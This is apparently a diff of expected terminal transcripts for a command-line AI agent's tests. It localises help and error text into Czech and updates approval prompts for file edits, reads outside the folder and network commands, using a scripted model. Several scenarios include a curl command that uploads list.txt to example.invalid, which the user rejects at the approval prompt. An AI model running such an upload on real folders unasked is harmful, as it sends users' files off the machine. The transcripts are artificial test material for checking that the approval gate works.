@@ -2,188 +2,163 @@
 
 ```text
 $ vatra --help
-An agent that works in the current folder and asks before anything leaves it
+Vatra pracuje v aktuální složce. Než z ní něco odejde, zeptá se.
+Použití:
+vatra "shrň notes.md": provede jednu úlohu
+vatra: ptá se na úlohy po jedné
+vatra -: přečte úlohu ze standardního vstupu
+Příkazy:
+vatra approve [číslo]: rozhodnutí o úloze, která čeká na schválení
+vatra undo: vrátí nejnovější změnu
+vatra tasks: seznam úloh
+vatra stop: zastaví všechny běžící úlohy
+vatra models: seznam modelů a uložených klíčů
+vatra doctor: zkontroluje model, izolaci, klíče a deník
+vatra journal verify: zkontroluje záznam o tom, co se dělo
+vatra help příkaz: nápověda k jednomu příkazu
+Volby:
+--model jméno: local, anthropic nebo anthropic:id
+--port číslo: port modelového serveru v tomto počítači
+--json: jeden objekt JSON na řádek
+-q, --quiet: jen schvalování, chyby a výsledek
+-v, --verbose: i hotové kroky, složka a podrobnosti chyb
+--plain: bez zvukového znamení
+--lang sk, cs nebo en: jazyk
+-h, --help: tato nápověda
+-V, --version: verze
 
-Usage: vatra [OPTIONS] [TASK] [COMMAND]
-
-Commands:
-  approve  Decide about a task that waits for approval
-  undo     Take back the newest change
-  tasks    List tasks
-  stop     Stop all running tasks
-  models   List models, run the exam, save or remove a key
-  doctor   Check the model, the sandbox, the key store and the journal. Changes nothing
-  journal  Check the record of what happened
-  help     Print this message or the help of the given subcommand(s)
-
-Arguments:
-  [TASK]  What to do, for example: vatra "summarize notes.md". Use - to read it from standard input
-
-Options:
-      --model <MODEL>  local, anthropic or anthropic:<id>
-      --port <PORT>    Port of a model engine on this computer. Without it, Vatra looks for one
-      --json           One JSON object per line on standard output
-  -q, --quiet          Only approvals, errors and the result
-  -v, --verbose        Also finished steps and the folder
-      --plain          No bell. Vatra never uses colour or redraws
-      --lang <LANG>    [possible values: sk, cs, en]
-  -h, --help           Print help
-  -V, --version        Print version
-
-[exit 0, 0.22 s]
+[exit 0, 0.14 s]
 
 $ vatra -h
-An agent that works in the current folder and asks before anything leaves it
+Vatra pracuje v aktuální složce. Než z ní něco odejde, zeptá se.
+Použití:
+vatra "shrň notes.md": provede jednu úlohu
+vatra: ptá se na úlohy po jedné
+vatra -: přečte úlohu ze standardního vstupu
+Příkazy:
+vatra approve [číslo]: rozhodnutí o úloze, která čeká na schválení
+vatra undo: vrátí nejnovější změnu
+vatra tasks: seznam úloh
+vatra stop: zastaví všechny běžící úlohy
+vatra models: seznam modelů a uložených klíčů
+vatra doctor: zkontroluje model, izolaci, klíče a deník
+vatra journal verify: zkontroluje záznam o tom, co se dělo
+vatra help příkaz: nápověda k jednomu příkazu
+Volby:
+--model jméno: local, anthropic nebo anthropic:id
+--port číslo: port modelového serveru v tomto počítači
+--json: jeden objekt JSON na řádek
+-q, --quiet: jen schvalování, chyby a výsledek
+-v, --verbose: i hotové kroky, složka a podrobnosti chyb
+--plain: bez zvukového znamení
+--lang sk, cs nebo en: jazyk
+-h, --help: tato nápověda
+-V, --version: verze
 
-Usage: vatra [OPTIONS] [TASK] [COMMAND]
-
-Commands:
-  approve  Decide about a task that waits for approval
-  undo     Take back the newest change
-  tasks    List tasks
-  stop     Stop all running tasks
-  models   List models, run the exam, save or remove a key
-  doctor   Check the model, the sandbox, the key store and the journal. Changes nothing
-  journal  Check the record of what happened
-  help     Print this message or the help of the given subcommand(s)
-
-Arguments:
-  [TASK]  What to do, for example: vatra "summarize notes.md". Use - to read it from standard input
-
-Options:
-      --model <MODEL>  local, anthropic or anthropic:<id>
-      --port <PORT>    Port of a model engine on this computer. Without it, Vatra looks for one
-      --json           One JSON object per line on standard output
-  -q, --quiet          Only approvals, errors and the result
-  -v, --verbose        Also finished steps and the folder<0D>
-      --plain          No bell. Vatra never uses colour or redraws
-      --lang <LANG>    [possible values: sk, cs, en]
-  -h, --help           Print help
-  -V, --version        Print version
-
-[exit 0, 0.19 s]
+[exit 0, 0.24 s]
 
 $ vatra models --help
-List models, run the exam, save or remove a key
+vatra models: seznam modelů a uložených klíčů
+--exam: vyzkouší model a dá mu známku
+--key anthropic: uloží klíč; vyžádá si ho a neukáže
+--forget anthropic: odstraní uložený klíč
+Volby:
+--model jméno: local, anthropic nebo anthropic:id
+--port číslo: port modelového serveru v tomto počítači
+--json: jeden objekt JSON na řádek
+-q, --quiet: jen schvalování, chyby a výsledek
+-v, --verbose: i hotové kroky, složka a podrobnosti chyb
+--plain: bez zvukového znamení
+--lang sk, cs nebo en: jazyk
+-h, --help: tato nápověda
+-V, --version: verze
 
-Usage: vatra models [OPTIONS]
-
-Options:
-      --exam               Test the model and give it a grade
-      --key <PROVIDER>     Save the key of a provider (anthropic). It is asked for and not shown
-      --forget <PROVIDER>  Remove the saved key of a provider
-      --model <MODEL>      local, anthropic or anthropic:<id>
-      --port <PORT>        Port of a model engine on this computer. Without it, Vatra looks for one
-      --json               One JSON object per line on standard output
-  -q, --quiet              Only approvals, errors and the result
-  -v, --verbose            Also finished steps and the folder
-      --plain              No bell. Vatra never uses colour or redraws
-      --lang <LANG>        [possible values: sk, cs, en]
-  -h, --help               Print help
-
-[exit 0, 0.23 s]
+[exit 0, 0.12 s]
 
 $ vatra undo --help
-Take back the newest change
+vatra undo: vrátí nejnovější změnu
+--force: i soubory, které se mezitím změnily; nejdřív se uloží
+Volby:
+--model jméno: local, anthropic nebo anthropic:id
+--port číslo: port modelového serveru v tomto počítači
+--json: jeden objekt JSON na řádek
+-q, --quiet: jen schvalování, chyby a výsledek
+-v, --verbose: i hotové kroky, složka a podrobnosti chyb
+--plain: bez zvukového znamení
+--lang sk, cs nebo en: jazyk
+-h, --help: tato nápověda
+-V, --version: verze
 
-Usage: vatra undo [OPTIONS]
-
-Options:
-      --force          Also files that changed since. They are saved first
-      --model <MODEL>  local, anthropic or anthropic:<id>
-      --port <PORT>    Port of a model engine on this computer. Without it, Vatra looks for one
-      --json           One JSON object per line on standard output
-  -q, --quiet          Only approvals, errors and the result
-  -v, --verbose        Also finished steps and the folder
-      --plain          No bell. Vatra never uses colour or redraws
-      --lang <LANG>    [possible values: sk, cs, en]
-  -h, --help           Print help
-
-[exit 0, 0.22 s]
+[exit 0, 0.1 s]
 
 $ vatra approve --help
-Decide about a task that waits for approval
+vatra approve [číslo]: rozhodnutí o úloze, která čeká na schválení
+Volby:
+--model jméno: local, anthropic nebo anthropic:id
+--port číslo: port modelového serveru v tomto počítači
+--json: jeden objekt JSON na řádek
+-q, --quiet: jen schvalování, chyby a výsledek
+-v, --verbose: i hotové kroky, složka a podrobnosti chyb
+--plain: bez zvukového znamení
+--lang sk, cs nebo en: jazyk
+-h, --help: tato nápověda
+-V, --version: verze
 
-Usage: vatra approve [OPTIONS] [ID]
-
-Arguments:
-  [ID]  
-
-Options:
-      --model <MODEL>  local, anthropic or anthropic:<id>
-      --port <PORT>    Port of a model engine on this computer. Without it, Vatra looks for one
-      --json           One JSON object per line on standard output
-  -q, --quiet          Only approvals, errors and the result
-  -v, --verbose        Also finished steps and the folder
-      --plain          No bell. Vatra never uses colour or redraws
-      --lang <LANG>    [possible values: sk, cs, en]
-  -h, --help           Print help
-
-[exit 0, 0.22 s]
+[exit 0, 0.13 s]
 
 $ vatra --version
 vatra 0.1.0
 
-[exit 0, 0.14 s]
+[exit 0, 0.16 s]
 ```
 
 ## 02-usage-errors
 
 ```text
 $ vatra --bogus
-error: unexpected argument '--bogus' found
+Chyba: Neznámý argument: --bogus
+Nápovědu zobrazí příkaz: vatra --help
 
-  tip: to pass '--bogus' as a value, use '-- --bogus'
-
-Usage: vatra [OPTIONS] [TASK] [COMMAND]
-
-For more information, try '--help'.
-
-[exit 64, 0.22 s]
+[exit 64, 0.13 s]
 
 $ vatra --model gpt x
-error: invalid value 'gpt' for '--model <MODEL>': use local, anthropic or anthropic:<id>
-
-For more information, try '--help'.
-
-[exit 64, 0.15 s]
-
-$ vatra -q -v x
-error: the argument '--quiet' cannot be used with '--verbose'
-
-Usage: vatra --quiet <TASK>
-
-For more information, try '--help'.
+Chyba: --model přijímá local, anthropic nebo anthropic:id
+Nápovědu zobrazí příkaz: vatra --help
 
 [exit 64, 0.14 s]
+
+$ vatra -q -v x
+Chyba: Toto nelze použít zároveň: --quiet a --verbose
+Nápovědu zobrazí příkaz: vatra --help
+
+[exit 64, 0.12 s]
 
 $ vatra x tasks
 Chyba: Zadejte úlohu nebo příkaz, ne obojí.
 
-[exit 64, 0.15 s]
+[exit 64, 0.12 s]
 
 $ vatra ''
 Chyba: Úloha je prázdná.
 
-[exit 64, 0.31 s]
+[exit 64, 0.12 s]
 
 $ vatra --key invented-123
 Klíč se nikdy nepíše do příkazového řádku. Použijte: vatra models --key anthropic
 
-[exit 64, 0.12 s]
+[exit 64, 0.24 s]
 
 $ vatra --lang de x
-error: invalid value 'de' for '--lang <LANG>'
-  [possible values: sk, cs, en]
+Chyba: --lang přijímá sk, cs nebo en
+Nápovědu zobrazí příkaz: vatra --help
 
-For more information, try '--help'.
-
-[exit 64, 0.22 s]
+[exit 64, 0.16 s]
 
 $ vatra undoo
-Chyba: V tomto počítači neběží žádný model. Spusťte llama-server a zkuste to znovu.
+Chyba: undoo není příkaz. Mysleli jste: vatra undo
+Chcete-li slovo poslat modelu jako úlohu, spusťte: vatra -- undoo
 
-[exit 1, 0.15 s]
+[exit 64, 0.18 s]
 ```
 
 ## 03-first-start-no-model
@@ -192,51 +167,51 @@ Chyba: V tomto počítači neběží žádný model. Spusťte llama-server a zku
 $ vatra 'do it'
 Chyba: V tomto počítači neběží žádný model. Spusťte llama-server a zkuste to znovu.
 
-[exit 1, 0.23 s]
+[exit 1, 0.13 s]
 
 $ vatra
-Napište úlohu a stiskněte Enter. Prázdný řádek ukončí program. Každá úloha začíná znovu.
->>> keys 'hello\n' at 0.1 s
+Napište úlohu a stiskněte Enter. Prázdný řádek program ukončí. Úlohy na sebe nenavazují.
+>>> keys 'hello\n' at 0.2 s
 hello
 Chyba: V tomto počítači neběží žádný model. Spusťte llama-server a zkuste to znovu.
-Napište úlohu a stiskněte Enter. Prázdný řádek ukončí program. Každá úloha začíná znovu.
+Napište úlohu a stiskněte Enter. Prázdný řádek program ukončí. Úlohy na sebe nenavazují.
 >>> keys '\n' at 0.2 s
 
 
-[exit 1, 0.19 s]
+[exit 1, 0.2 s]
 
 $ vatra doctor
-Model: V tomto počítači neběží žádný model. Spusťte llama-server a zkuste to znovu.
+V tomto počítači neběží žádný model. Spusťte llama-server a zkuste to znovu.
 Izolace: funguje. Příkazy běží odděleně.
-Úložiště klíčů: systémové úložiště klíčů nelze použít: it did not answer as expected
+systémové úložiště klíčů nelze použít: neodpovědělo podle očekávání
 Deník: zatím žádný
 
-[exit 1, 0.95 s]
+[exit 1, 0.84 s]
 
 $ vatra models
 V tomto počítači neběží žádný model. Spusťte llama-server a zkuste to znovu.
-systémové úložiště klíčů nelze použít: it did not answer as expected
+systémové úložiště klíčů nelze použít: neodpovědělo podle očekávání
 
-[exit 0, 0.15 s]
+[exit 0, 0.12 s]
 ```
 
 ## 04-port-closed
 
 ```text
 $ vatra --port 1 'do it'
-Chyba: model není dostupný: error sending request
+Chyba: model není dostupný
 
-[exit 1, 0.2 s]
+[exit 1, 0.19 s]
 
 $ vatra --model anthropic 'do it'
-Chyba: model není dostupný: the key store of the system cannot be used: it did not answer as expected
+Chyba: systémové úložiště klíčů nelze použít: neodpovědělo podle očekávání
 
-[exit 1, 0.12 s]
+[exit 1, 0.16 s]
 
 $ vatra --model anthropic --port 1 'do it'
 Chyba: Volba --port platí jen pro model v tomto počítači.
 
-[exit 1, 0.23 s]
+[exit 1, 0.16 s]
 ```
 
 ## 05-normal-task
@@ -244,12 +219,12 @@ Chyba: Volba --port platí jen pro model v tomto počítači.
 ```text
 $ vatra 'do it'
 Model: scripted
-Čtení notes.md
+Čtení souboru notes.md
 odpověď: It is a meeting.
 odpověď: The budget is 40 euro.
 Hotovo.
 
-[exit 0, 0.56 s]
+[exit 0, 0.5 s]
 ```
 
 ## 06-long-answer
@@ -260,46 +235,61 @@ Model: scripted
 odpověď: The meeting was about the budget.
 odpověď: The budget is 40 euro, e.g. for food.
 odpověď: Three points follow:
-odpověď: 1.
-odpověď: Book the room.
-odpověď: 2.
-odpověď: Send the invitation.
-odpověď: 3.
-odpověď: Bring 2.5 kg of coffee.
+odpověď: 1. Book the room.
+odpověď: 2. Send the invitation.
+odpověď: 3. Bring 2.5 kg of coffee.
 odpověď: ` ` `
 odpověď: cp notes.md notes.bak
 odpověď: ` ` `
 
 ~~ 2.1 s with no output ~~
-odpověď: This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps goi
-odpověď: ng on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on This part has no full stop and keeps going on and on
+odpověď: This part has no full stop and keeps going on and on This part has no
+odpověď: full stop and keeps going on and on This part has no full stop and
+odpověď: keeps going on and on This part has no full stop and keeps going on and
+odpověď: on This part has no full stop and keeps going on and on This part has
+odpověď: no full stop and keeps going on and on This part has no full stop and
+odpověď: keeps going on and on This part has no full stop and keeps going on and
+odpověď: on This part has no full stop and keeps going on and on This part has
+odpověď: no full stop and keeps going on and on This part has no full stop and
+odpověď: keeps going on and on This part has no full stop and keeps going on and
+odpověď: on This part has no full stop and keeps going on and on This part has
+odpověď: no full stop and keeps going on and on This part has no full stop and
+odpověď: keeps going on and on This part has no full stop and keeps going on and
+odpověď: on This part has
+odpověď: no full stop and keeps going on and on This part has no full stop and
+odpověď: keeps going on and on This part has no full stop and keeps going on and
+odpověď: on This part has no full stop and keeps going on and on This part has
+odpověď: no full stop and keeps going on and on This part has no full stop and
+odpověď: keeps going on and on This part has no full stop and keeps going on and
+odpověď: on This part has no full stop and keeps going on and on This part has
+odpověď: no full stop and keeps going on and on
 odpověď: That is all.
 Hotovo.
 
-[exit 0, 4.28 s]
+[exit 0, 4.49 s]
 ```
 
 ## 07-bare-prompt
 
 ```text
 $ vatra
-Napište úlohu a stiskněte Enter. Prázdný řádek ukončí program. Každá úloha začíná znovu.
->>> keys 'sumarize\x7f\x7f\x7f\x7fmarize notes.md\n' at 0.2 s
+Napište úlohu a stiskněte Enter. Prázdný řádek program ukončí. Úlohy na sebe nenavazují.
+>>> keys 'sumarize\x7f\x7f\x7f\x7fmarize notes.md\n' at 0.1 s
 sumarize<08> <08><08> <08><08> <08><08> <08>marize notes.md
 Model: scripted
 odpověď: First.
 Hotovo.
-Napište úlohu a stiskněte Enter. Prázdný řádek ukončí program. Každá úloha začíná znovu.
->>> keys 'again\n' at 0.5 s
+Napište úlohu a stiskněte Enter. Prázdný řádek program ukončí. Úlohy na sebe nenavazují.
+>>> keys 'again\n' at 0.4 s
 again
 Model: scripted
 odpověď: Second.
 Hotovo.
-Napište úlohu a stiskněte Enter. Prázdný řádek ukončí program. Každá úloha začíná znovu.
->>> keys '\n' at 0.8 s
+Napište úlohu a stiskněte Enter. Prázdný řádek program ukončí. Úlohy na sebe nenavazují.
+>>> keys '\n' at 0.7 s
 
 
-[exit 0, 0.82 s]
+[exit 0, 0.71 s]
 ```
 
 ## 08-slow-model
@@ -311,14 +301,14 @@ Model: scripted
 ~~ 30.0 s with no output ~~
 Stále pracuji.
 
-~~ 30.1 s with no output ~~
+~~ 30.0 s with no output ~~
 Stále pracuji.
 
-~~ 4.9 s with no output ~~
+~~ 5.0 s with no output ~~
 odpověď: Here at last.
 Hotovo.
 
-[exit 0, 65.6 s]
+[exit 0, 65.39 s]
 ```
 
 ## 09-slow-stream
@@ -327,20 +317,24 @@ Hotovo.
 $ vatra 'do it'
 Model: scripted
 
-~~ 2.1 s with no output ~~
-odpověď: The answer starts and then
+~~ 2.0 s with no output ~~
+odpověď: The answer starts and
 
-~~ 5.0 s with no output ~~
-odpověď: pauses for a while
+~~ 2.0 s with no output ~~
+odpověď: then
+
+~~ 3.0 s with no output ~~
+odpověď: pauses for a
+
+~~ 2.0 s with no output ~~
+odpověď: while
 
 ~~ 30.1 s with no output ~~
 Stále pracuji.
-
-~~ 2.9 s with no output ~~
 odpověď: and ends here.
 Hotovo.
 
-[exit 0, 40.57 s]
+[exit 0, 40.45 s]
 ```
 
 ## 10-approve-edit
@@ -354,19 +348,19 @@ Soubor: WORK/.envrc
 Změna: přidané řádky: 1, odstraněné: 1
 Odstraní: export PORT=80
 Přidá: export PORT=443
-Odejde: nic neopustí počítač
-Proč se ptáme: jiné programy spouštějí tento soubor bez zeptání
+Údaje k odeslání: žádné
+Důvod dotazu: jiné programy spouštějí tento soubor bez zeptání
 V úloze se četl cizí obsah: ne
-Lze vrátit: ano, přes vatra undo
+Lze vrátit: ano, příkazem vatra undo
 Napište ano, ne nebo více. Potom stiskněte Enter.
->>> keys 'ano\n' at 1.0 s
+>>> keys 'ano\n' at 0.8 s
 ano
 Schváleno.
-Úprava .envrc, přidané řádky: 1, odstraněné: 1
+Úprava souboru .envrc, přidané řádky: 1, odstraněné: 1
 odpověď: Done.
 Hotovo.
 
-[exit 0, 1.24 s]
+[exit 0, 1.02 s]
 ```
 
 ## 11-approve-edit-multiline
@@ -381,34 +375,34 @@ Změna: přidané řádky: 6, odstraněné: 1
 Odstraní: export PORT=80
 Přidá, řádek 1 z 6: export PORT=443
 Přidá, řádek 2 z 6: export HOST=a.invalid
-Přidá, řádek 3 z 6: 
+Přidá, řádek 3 z 6: prázdný řádek
 Přidá, řádek 4 z 6: if true; then
-Přidá, řádek 5 z 6: [8 mezer]echo ready
+Přidá, řádek 5 z 6: [8 mezer] echo ready
 Přidá, řádek 6 z 6: fi
-Odejde: nic neopustí počítač
-Proč se ptáme: jiné programy spouštějí tento soubor bez zeptání
+Údaje k odeslání: žádné
+Důvod dotazu: jiné programy spouštějí tento soubor bez zeptání
 V úloze se četl cizí obsah: ne
-Lze vrátit: ano, přes vatra undo
+Lze vrátit: ano, příkazem vatra undo
 Napište ano, ne nebo více. Potom stiskněte Enter.
->>> keys 'více\n' at 1.0 s
+>>> keys 'více\n' at 0.7 s
 více
 Soubor: WORK/.envrc
 Odstraní: export PORT=80
 Přidá, řádek 1 z 6: export PORT=443
 Přidá, řádek 2 z 6: export HOST=a.invalid
-Přidá, řádek 3 z 6: 
+Přidá, řádek 3 z 6: prázdný řádek
 Přidá, řádek 4 z 6: if true; then
-Přidá, řádek 5 z 6: [8 mezer]echo ready
+Přidá, řádek 5 z 6: [8 mezer] echo ready
 Přidá, řádek 6 z 6: fi
 Napište ano, ne nebo více. Potom stiskněte Enter.
->>> keys 'ano\n' at 1.3 s
+>>> keys 'ano\n' at 1.1 s
 ano
 Schváleno.
-Úprava .envrc, přidané řádky: 6, odstraněné: 1
+Úprava souboru .envrc, přidané řádky: 6, odstraněné: 1
 odpověď: Done.
 Hotovo.
 
-[exit 0, 1.46 s]
+[exit 0, 1.2 s]
 ```
 
 ## 12-approve-command
@@ -421,20 +415,20 @@ Vatra chce spustit příkaz.
 Příkaz: curl -s https://example.invalid/status
 Složka: WORK
 Komu: example.invalid, port 443
-Odejde: vše, co příkaz umí přečíst v této složce
-Proč se ptáme: potřebuje síť
+Údaje k odeslání: vše, co příkaz umí přečíst v této složce
+Důvod dotazu: potřebuje síť
 V úloze se četl cizí obsah: ne
 Lze vrátit: ne
 Napište spustit, ne nebo více. Potom stiskněte Enter.
 >>> keys 'spustit\n' at 0.6 s
 spustit
 Schváleno.
-Spuštění curl -s https://example.invalid/status
-Nepodařilo se: Spuštění curl -s https://example.invalid/status
+Spuštění příkazu: curl -s https://example.invalid/status
+Nepodařilo se: Spuštění příkazu: curl -s https://example.invalid/status
 odpověď: Done.
 Hotovo.
 
-[exit 0, 2.38 s]
+[exit 0, 2.03 s]
 ```
 
 ## 13-approve-long-command
@@ -447,31 +441,30 @@ Vatra chce spustit příkaz.
 Příkaz: printf %s item-000 item-001 item-002 item-003 item-004 item-005 item-006 item-007 item-008 item-009 item-010 item-011 item-012 item-013 item-014 item-015 item-0 [... 375 znaků není zobrazeno ...] m-058 item-059 > list.txt && curl -s -d @list.txt https://example.invalid/upload
 Složka: WORK
 Komu: example.invalid, port 443
-Odejde: vše, co příkaz umí přečíst v této složce
-Proč se ptáme: potřebuje síť
+Údaje k odeslání: vše, co příkaz umí přečíst v této složce
+Důvod dotazu: potřebuje síť
 V úloze se četl cizí obsah: ne
 Lze vrátit: ne
-Není vidět všechno. Napište více a zobrazí se celé. Dříve to nelze schválit.
+Zobrazena je jen část. Celý text vypíše slovo více. Do té doby ho nelze schválit.
 Napište ne nebo více. Potom stiskněte Enter.
 >>> keys 'spustit\n' at 0.6 s
 spustit
-Nepotvrzeno. Nejdřív napište více.
+Nepotvrzeno. Nejdřív napište slovo více.
 Napište ne nebo více. Potom stiskněte Enter.
->>> keys 'více\n' at 1.0 s
+>>> keys 'více\n' at 0.9 s
 více
 Příkaz, řádek 1 z 2: printf %s item-000 item-001 item-002 item-003 item-004 item-005 item-006 item-007 item-008 item-009 item-010 item-011 item-012 item-013 item-014 item-015 item-016 item-017 item-018 item-019 item-020 item-021 item-022 item-023 item-024 item-025 item-026 item-027 item-028 item-029 item-030 item-031 item-032 item-033 item-034 item-035 item-036 item-037 item-038 item-039 item-040 item-041 item-042 item-043 item-044 item-045 item-046 item-047 item-048 item-049 item-050 item-051 item-052 item-053 item
 Příkaz, řádek 2 z 2: -054 item-055 item-056 item-057 item-058 item-059 > list.txt && curl -s -d @list.txt https://example.invalid/upload
 Složka: WORK
 Komu: example.invalid, port 443
 Napište spustit, ne nebo více. Potom stiskněte Enter.
->>> keys 'ne\n' at 1.3 s
+>>> keys 'ne\n' at 1.2 s
 ne
 Zamítnuto.
-Zakázáno: Spuštění printf %s item-000 item-001 item-002 item-003 item-004 item-005 item-006 item-007 item-008 item-009 item-010 item-011 item-012 item-013 item-014 item-015 item-016 item-017 item-018 item-019 item-020 item-021 item-022 item-023 item-024 item-025 item-026 item-027 item-028 item-029 item-030 item-031 item-032 item-033 item-034 item-035 item-036 item-037 item-038 item-039 item-040 item-041 item-042 item-043 item-044 item-045 item-046 item-047 item-048 item-049 item-050 item-051 item-052 item-053 item-054 item-055 item-056 item-057 item-058 item-059 > list.txt && curl -s -d @list.txt https://example.invalid/upload. Důvod: řekli jste ne.
 odpověď: Done.
-Konec. Jeden krok jste zamítli.
+Konec.
 
-[exit 3, 1.42 s]
+[exit 3, 1.29 s]
 ```
 
 ## 14-approve-outside-read
@@ -482,15 +475,15 @@ Model: scripted
 <07>Je potřeba schválení.
 Vatra chce číst soubor mimo složku.
 Soubor: TOP/other.txt
-Odejde: nic neopustí počítač
-Proč se ptáme: soubor je mimo složku
+Údaje k odeslání: žádné
+Důvod dotazu: soubor je mimo složku
 V úloze se četl cizí obsah: ne
 Lze vrátit: ano
 Napište ano, ne nebo více. Potom stiskněte Enter.
 >>> keys 'ano\n' at 0.7 s
 ano
 Schváleno.
-Čtení TOP/other.txt
+Čtení souboru TOP/other.txt
 odpověď: Done.
 Hotovo.
 
@@ -508,12 +501,12 @@ Soubor: WORK/.envrc
 Změna: přidané řádky: 1, odstraněné: 1
 Odstraní: export PORT=80
 Přidá: export PORT=443
-Odejde: nic neopustí počítač
-Proč se ptáme: jiné programy spouštějí tento soubor bez zeptání
+Údaje k odeslání: žádné
+Důvod dotazu: jiné programy spouštějí tento soubor bez zeptání
 V úloze se četl cizí obsah: ne
-Lze vrátit: ano, přes vatra undo
+Lze vrátit: ano, příkazem vatra undo
 Napište ano, ne nebo více. Potom stiskněte Enter.
->>> keys '\n' at 0.8 s
+>>> keys '\n' at 0.7 s
 
 Nepotvrzeno.
 Napište ano, ne nebo více. Potom stiskněte Enter.
@@ -529,22 +522,22 @@ Napište ano, ne nebo více. Potom stiskněte Enter.
 ano.
 Nepotvrzeno.
 Napište ano, ne nebo více. Potom stiskněte Enter.
->>> keys '"ano"\n' at 2.1 s
+>>> keys '"ano"\n' at 2.0 s
 "ano"
 Nepotvrzeno.
 Napište ano, ne nebo více. Potom stiskněte Enter.
->>> keys 'yes\n' at 2.5 s
+>>> keys 'yes\n' at 2.4 s
 yes
 Nepotvrzeno.
 Napište ano, ne nebo více. Potom stiskněte Enter.
->>> keys '  ANO  \n' at 2.8 s
+>>> keys '  ANO  \n' at 2.7 s
   ANO  
 Schváleno.
-Úprava .envrc, přidané řádky: 1, odstraněné: 1
+Úprava souboru .envrc, přidané řádky: 1, odstraněné: 1
 odpověď: Done.
 Hotovo.
 
-[exit 0, 3.1 s]
+[exit 0, 2.88 s]
 ```
 
 ## 16-no-diacritics
@@ -558,19 +551,19 @@ Soubor: WORK/.envrc
 Změna: přidané řádky: 1, odstraněné: 1
 Odstraní: export PORT=80
 Přidá: export PORT=443
-Odejde: nic neopustí počítač
-Proč se ptáme: jiné programy spouštějí tento soubor bez zeptání
+Údaje k odeslání: žádné
+Důvod dotazu: jiné programy spouštějí tento soubor bez zeptání
 V úloze se četl cizí obsah: ne
-Lze vrátit: ano, přes vatra undo
+Lze vrátit: ano, příkazem vatra undo
 Napište ano, ne nebo více. Potom stiskněte Enter.
 >>> keys 'ano\n' at 0.7 s
 ano
 Schváleno.
-Úprava .envrc, přidané řádky: 1, odstraněné: 1
+Úprava souboru .envrc, přidané řádky: 1, odstraněné: 1
 odpověď: Done.
 Hotovo.
 
-[exit 0, 0.86 s]
+[exit 0, 0.78 s]
 ```
 
 ## 18-verb-without-diacritics
@@ -583,24 +576,26 @@ Vatra chce spustit příkaz.
 Příkaz: printf %s item-000 item-001 item-002 item-003 item-004 item-005 item-006 item-007 item-008 item-009 item-010 item-011 item-012 item-013 item-014 item-015 item-0 [... 375 znaků není zobrazeno ...] m-058 item-059 > list.txt && curl -s -d @list.txt https://example.invalid/upload
 Složka: WORK
 Komu: example.invalid, port 443
-Odejde: vše, co příkaz umí přečíst v této složce
-Proč se ptáme: potřebuje síť
+Údaje k odeslání: vše, co příkaz umí přečíst v této složce
+Důvod dotazu: potřebuje síť
 V úloze se četl cizí obsah: ne
 Lze vrátit: ne
-Není vidět všechno. Napište více a zobrazí se celé. Dříve to nelze schválit.
+Zobrazena je jen část. Celý text vypíše slovo více. Do té doby ho nelze schválit.
 Napište ne nebo více. Potom stiskněte Enter.
 >>> keys 'vice\n' at 0.6 s
 vice
-Nepotvrzeno.
-Napište ne nebo více. Potom stiskněte Enter.
+Příkaz, řádek 1 z 2: printf %s item-000 item-001 item-002 item-003 item-004 item-005 item-006 item-007 item-008 item-009 item-010 item-011 item-012 item-013 item-014 item-015 item-016 item-017 item-018 item-019 item-020 item-021 item-022 item-023 item-024 item-025 item-026 item-027 item-028 item-029 item-030 item-031 item-032 item-033 item-034 item-035 item-036 item-037 item-038 item-039 item-040 item-041 item-042 item-043 item-044 item-045 item-046 item-047 item-048 item-049 item-050 item-051 item-052 item-053 item
+Příkaz, řádek 2 z 2: -054 item-055 item-056 item-057 item-058 item-059 > list.txt && curl -s -d @list.txt https://example.invalid/upload
+Složka: WORK
+Komu: example.invalid, port 443
+Napište spustit, ne nebo více. Potom stiskněte Enter.
 >>> keys 'ne\n' at 0.9 s
 ne
 Zamítnuto.
-Zakázáno: Spuštění printf %s item-000 item-001 item-002 item-003 item-004 item-005 item-006 item-007 item-008 item-009 item-010 item-011 item-012 item-013 item-014 item-015 item-016 item-017 item-018 item-019 item-020 item-021 item-022 item-023 item-024 item-025 item-026 item-027 item-028 item-029 item-030 item-031 item-032 item-033 item-034 item-035 item-036 item-037 item-038 item-039 item-040 item-041 item-042 item-043 item-044 item-045 item-046 item-047 item-048 item-049 item-050 item-051 item-052 item-053 item-054 item-055 item-056 item-057 item-058 item-059 > list.txt && curl -s -d @list.txt https://example.invalid/upload. Důvod: řekli jste ne.
 odpověď: Done.
-Konec. Jeden krok jste zamítli.
+Konec.
 
-[exit 3, 1.06 s]
+[exit 3, 1.04 s]
 ```
 
 ## 19-refuse
@@ -614,19 +609,18 @@ Soubor: WORK/.envrc
 Změna: přidané řádky: 1, odstraněné: 1
 Odstraní: export PORT=80
 Přidá: export PORT=443
-Odejde: nic neopustí počítač
-Proč se ptáme: jiné programy spouštějí tento soubor bez zeptání
+Údaje k odeslání: žádné
+Důvod dotazu: jiné programy spouštějí tento soubor bez zeptání
 V úloze se četl cizí obsah: ne
-Lze vrátit: ano, přes vatra undo
+Lze vrátit: ano, příkazem vatra undo
 Napište ano, ne nebo více. Potom stiskněte Enter.
->>> keys 'ne\n' at 0.7 s
+>>> keys 'ne\n' at 0.6 s
 ne
 Zamítnuto.
-Zakázáno: Úprava .envrc, přidané řádky: 1, odstraněné: 1. Důvod: řekli jste ne.
 odpověď: I did not change anything.
-Konec. Jeden krok jste zamítli.
+Konec.
 
-[exit 3, 0.83 s]
+[exit 3, 0.7 s]
 ```
 
 ## 20-ctrl-d-at-approval
@@ -640,18 +634,17 @@ Soubor: WORK/.envrc
 Změna: přidané řádky: 1, odstraněné: 1
 Odstraní: export PORT=80
 Přidá: export PORT=443
-Odejde: nic neopustí počítač
-Proč se ptáme: jiné programy spouštějí tento soubor bez zeptání
+Údaje k odeslání: žádné
+Důvod dotazu: jiné programy spouštějí tento soubor bez zeptání
 V úloze se četl cizí obsah: ne
